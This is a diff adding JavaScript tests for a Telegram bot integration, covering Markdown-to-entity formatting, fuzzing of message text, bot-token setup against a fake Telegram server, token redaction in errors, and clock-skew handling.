+    ["@**someone** and **main**.rs, foo.bar(), and/or, #1, 12:30, e.g. this", "`@someone` and `main.rs`, `foo.bar()`, and/or, #1, 12:30, e.g. this"],
+    ["card 4111 1111 1111 1111, phone +49 151 1234 5678, a@example.org, 192.0.2.17:8080, $USD", "card `4111 1111 1111 1111`, phone `+49 151 1234 5678`, `a@example.org`, `192.0.2.17:8080`, `$USD`"],
+    ["Type /slash-rc confirm 123456 or $slash-rc telegram pair, not/slash-rc", "Type `/slash-rc confirm 123456` or `$slash-rc telegram pair`, not/slash-rc"],
+  ];
+  for (const [text, want] of all) assert.equal(look(shown(text)), want);
+  for (const [text] of all) for (const s of taps(shown(text))) assert.match(s, /https?:\/\//);
+  assert.equal(look(shown("*as* `it` is, a.sh", "note")), "*as* `it` is, `a.sh`");
+  assert.equal(look(shown("npm test > a.sh", "step")), "`npm test > a.sh`");
+});
+
+test("more looks than a message can have are made fewer, and at last it is shown as it was written", () => {
+  const names = shown(Array.from({ length: 160 }, (_, i) => `**b${i}** \`f${i}\``).join(" "));
+  assert.ok(names.entities.length <= 100 && names.entities.every((e) => e.type === "code") && names.text.startsWith("b0 f0 b1 f1"));
+  const links = Array.from({ length: 120 }, (_, i) => `[l${i}](https://e.org/${i})`).join("\n"), raw = shown(links);
+  assert.deepEqual([raw.entities.length, raw.text], [1, links]);
+  assert.deepEqual([1000, 1100].map((n) => shown(`${"\t".repeat(n)}x`, "step").text.length), [4001, 1101], "tabs take less room where there is little");
+  assert.throws(() => draw({ kind: "text", from: "note", text: "\u202e" }), { never: true });
+  assert.throws(() => draw({ kind: "text", from: "note", text: "x".repeat(4097) }), { never: true });
+});
+
+test("whatever a tool writes, Telegram would take it, and nothing but links could be tapped on", () => {
+  const bits = ["**", "*", "_", "~~", "`", "```", "```js\n", "\n```\n", "\n", "\n\n", "\n- ", "\n1. ", "\n> ", "\n# ", "\n---\n", "| a | b |\n|---|--:|\n| 1 | 2 |\n", "[x](https://docs.example.org/a)", "[t](https://t.me/abc)", "[r](./README.md)", "<b>", "&lt;", "&#x202e;", "\\*", "\t", " ", " ", " ", " ", "a", "word", "README.md", "main.rs", "@someone", "/stop", "/slash-rc confirm 123456", "~/bin", "/work/atlas", "#tag", "#1", "$HOME", "$USD", "a@example.org", "192.0.2.17", "+4915112345678", "+491511234", "4111 1111 1111 1111", "4111111111111111", "4111  1111 1111  1111", "EQ_not_a_real_address_not_a_real_address_not_a_r", "UQ+not/a/real/address+not/a/real/address+not/a/r", "a@run.json", "☃.net", "✅.Next", "उदाहरण.भारत", "#·tag", "x\ufeff.sh", "tg://resolve?domain=x", "https://example.org", "(see x.sh)", "“run.sh”", "node.js", "e\u030a", "日本語", "👩‍💻", "\ud83d", "\u202e", "\u2028", "\0", "⟦U+202E right-to-left override⟧", "- [ ] ", "12:30", ".", ",", ":", "/", "@", "#", "(", ")", "[", "]", "|"];
+  let seed = 7;
+  const random = () => { seed = (seed + 0x6d2b79f5) | 0; let n = Math.imul(seed ^ (seed >>> 15), 1 | seed); n = (n + Math.imul(n ^ (n >>> 7), 61 | n)) ^ n; return ((n ^ (n >>> 14)) >>> 0) / 4294967296; };
+  for (let i = 0; i < 600; i++) {
+    const text = Array.from({ length: 1 + Math.floor(random() * (i % 9 ? 14 : 300)) }, () => bits[Math.floor(random() * bits.length)]).join("").slice(0, 3500);
+    for (const from of ["tool", "computer", "note", "step"]) {
+      let m;
+      try { m = shown(text, from); } catch (e) { if (e.never && !text.replace(/[\s\u202e\u2028]/g, "")) continue; throw Object.assign(e, { message: `${e.message} in ${from} ${JSON.stringify(text)}` }); }
+      for (const e of m.taps) assert.match(m.text.slice(Math.max(0, e.offset - 9), e.offset + e.length), /https?:\/\//, `${from}: ${JSON.stringify(text)}`);
+    }
+  }
+});
+
+test("pieces that look in some way are put together as Telegram wants them", () => {
+  const bold = (...of) => ({ type: "bold", of }), code = (...of) => ({ type: "code", of });
+  assert.deepEqual(compose([bold("a", bold("b"), code("c"), " ", code("d")), bold(" ")]), { text: "abc d ", entities: [{ type: "bold", offset: 0, length: 2 }, { type: "code", offset: 2, length: 1 }, { type: "code", offset: 4, length: 1 }] });
+  assert.deepEqual(compose(["\ud83d", "\r\nx\u0007"]).text, "\ufffd\nx\ufffd");
+  assert.deepEqual(detect("see a.sh and https://example.org/a.sh, not b.js", []).map((e) => e.type), ["url", "url"], "the stand-in finds what Telegram would");
+});
+
+// ---- setting it up
+
+test("the steps fit in a terminal, and a token is told from anything else", () => {
+  const steps = setup.steps({ computer: "desk", command: "slash-rc" }), [field] = setup.fields;
+  assert.ok(steps.every((l) => l.length <= 130));
+  const name = steps.find((l) => /_bot$/.test(l)).trim();
+  assert.match(name, /^[A-Za-z][A-Za-z0-9_]{4,31}$/);
+  assert.notEqual(name, setup.steps({}).find((l) => /_bot$/.test(l)).trim(), "another one each time");
+  assert.doesNotMatch(steps.join(), /desk/);
+  assert.deepEqual([field.key, field.secret, ...[TOKEN, "12345", "@slash_rc_example_bot", `bot${TOKEN}`, "12345:short"].map((v) => field.looks.test(v))], ["token", true, true, false, false, false, false]);
+});
+
+test("setting up tries the token and gives the bot what it needs, and nothing else", async (t) => {
+  const tg = await FakeTelegram.start({ topics: false });
+  t.after(() => tg.close());
+  assert.deepEqual(await setup.check({ token: TOKEN }, { url: tg.url }), ACCOUNT);
+  const { has_topics_enabled, allows_users_to_create_topics, ...others } = tg.me;
+  assert.deepEqual([has_topics_enabled, allows_users_to_create_topics], [true, false]);
+  assert.deepEqual(Object.entries(others).filter(([k, v]) => /^(can|supports)_/.test(k) && v), [], "it can do nothing in groups, for others or for businesses");
+  assert.deepEqual([tg.profile.commands.map((c) => c.command), tg.picture, tg.count("getUpdates"), tg.wrong], [["stop", "delete"], true, 0, []]);
+  assert.doesNotMatch(JSON.stringify(tg.profile), /desk/);
+  await setup.check({ token: TOKEN }, { url: tg.url });
+  assert.equal(tg.count("setMyProfilePhoto"), 1, "a picture that is there stays");
+});
+
+test("what can go wrong while setting up is said in a sentence, without the token", async (t) => {
+  const tg = await FakeTelegram.start(), check = (token = TOKEN) => setup.check({ token }, { url: tg.url }), fails = async (what, token) => {
+    const e = await check(token).then(() => assert.fail("it worked"), (x) => x);
+    assert.match(e.message, what);
+    assert.doesNotMatch(`${e.message} ${e.stack} ${JSON.stringify(e)} ${e.cause}`, /not-a-real/);
+  };
+  t.after(() => tg.close());
+  await fails(/^Telegram doesn't know this token\. Copy it again: send @BotFather \/token and choose the bot\.$/, "12345:another-token-that-is-not-a-real-one");
+  await fails(/^Telegram doesn't know this token/, "12345:not-a-real-one");
+  tg.webhook = "https://bot.example.org/hook";
+  await fails(/^Another program uses this bot already\. Make a new one for this computer: send @BotFather \/newbot\.$/);
+  tg.webhook = "";
+  tg.slowDown("getMe", 7);
+  await fails(/^Telegram asks to wait 7 seconds\. Try again then\.$/);
+  tg.fault("getMe", [500, "Internal Server Error"]);
+  await fails(/^Telegram didn't take that \(HTTP_500\)\. Try again in a minute\.$/);
+  // What isn't needed for it to work isn't a reason to stop, and one setting that is refused doesn't cost the others.
+  for (const m of ["setMySettings", "setMyCommands", "setMyDescription", "setMyShortDescription", "setMyProfilePhoto"]) tg.fault(m, [400, "Bad Request: not here"]);
+  assert.deepEqual(await check(), ACCOUNT);
+  assert.deepEqual([tg.me.has_topics_enabled, tg.me.allows_users_to_create_topics, tg.me.can_join_groups], [true, false, false]);
+  tg.down = true;
+  await fails(/^Telegram can't be reached from this computer\. Check its internet connection: some networks don't let Telegram through\.$/);
+  assert.deepEqual(tg.wrong, []);
+});
+
+test("an error says nothing of the token, whatever happens to a request", async (t) => {
+  const tg = await FakeTelegram.start(), telegram = new Telegram(TOKEN, { url: tg.url }), fails = async (code) => {
+    const e = await telegram.call("getMe").then(() => assert.fail("it worked"), (x) => x);
+    assert.equal(e.code, code);
+    assert.doesNotMatch(`${e.message} ${e.stack} ${JSON.stringify(e)} ${e.cause}`, /not-a-real|127\.0\.0\.1/);
+  };
+  t.after(() => tg.close());
+  tg.fault("getMe", "cut");
+  await fails("UND_ERR_SOCKET");
+  tg.fault("getMe", [400, `Bad Request: can't parse ${TOKEN}`]);
+  await fails("HTTP_400");
+  telegram.url = "http://127.0.0.1:1";
+  await telegram.call("getMe").then(() => assert.fail("it worked"), (e) => { assert.equal(e.network, true); assert.doesNotMatch(`${e.message} ${e.stack} ${e.cause}`, /not-a-real/); });
+});
+
+test("what time it is at Telegram's isn't taken from an answer that this computer slept over", async (t) => {
+  let off = 0;
+  const tg = await FakeTelegram.start({ skew: 3 * HOUR }), telegram = new Telegram(TOKEN, { url: tg.url, now: () => Date.now() + off });
+  t.after(() => tg.close());
+  assert.equal(telegram.skew, null);
+  await telegram.call("getMe");
+  assert.ok(Math.abs(telegram.skew - 3 * HOUR) < 1500);
+  tg.fault("getMe", "late");
+  const late = telegram.call("getMe");
+  await sleep(20);
+  off = 10 * 60e3; // it wakes up: ten minutes have gone by, but not by the clock that measures how long something takes
+  tg.skew += off;
+  await late;
+  assert.equal(telegram.skew, null, "nobody knows until the next answer");
+  await telegram.call("getMe");
+  assert.ok(Math.abs(telegram.skew - 3 * HOUR) < 1500);
+});
+
+test("it is one of the chat apps that this version comes with", async () => {
+  const chats = new Chats({ config: structuredClone(DEFAULTS), computer: "desk", folder: tempDir() });
+  await chats.use(new Core({ config: structuredClone(DEFAULTS), computer: "desk", devices: chats.devices }));
+  assert.equal((await load("telegram")).Service, Service);
+  assert.deepEqual(chats.status().telegram, { configured: false });
+  await chats.setUp("telegram", ACCOUNT);
+  assert.deepEqual(chats.status().telegram, { configured: true, state: "off", text: "Not connected: nothing is shared with it right now.", bot: "slash-rc", where: "@slash_rc_example_bot", url: "https://t.me/slash_rc_example_bot" });
+  chats.stop();
+});
